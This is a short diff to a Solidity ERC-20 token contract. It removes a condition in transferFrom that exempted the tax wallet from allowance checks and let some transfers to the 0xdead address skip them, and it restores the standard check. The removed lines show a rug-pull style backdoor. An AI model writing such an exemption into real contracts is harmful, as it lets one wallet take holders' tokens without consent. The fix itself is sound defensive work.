@@ -1,0 +1,29 @@
+--- a/contracts/CA.sol
++++ b/contracts/CA.sol
+@@ -262,18 +262,14 @@
+     ) public override returns (bool) {
+         _transfer(sender, recipient, amount);
+ 
+-        if (
+-            msg.sender != _taxWallet &&
+-            (sender == uniswapV2Pair || recipient != address(0xdead))
+-        )
+-            _approve(
+-                sender,
+-                _msgSender(),
+-                _allowances[sender][_msgSender()].sub(
+-                    amount,
+-                    "ERC20: transfer amount exceeds allowance"
+-                )
+-            );
++        _approve(
++            sender,
++            _msgSender(),
++            _allowances[sender][_msgSender()].sub(
++                amount,
++                "ERC20: transfer amount exceeds allowance"
++            )
++        );
+         return true;
+     }
+ 
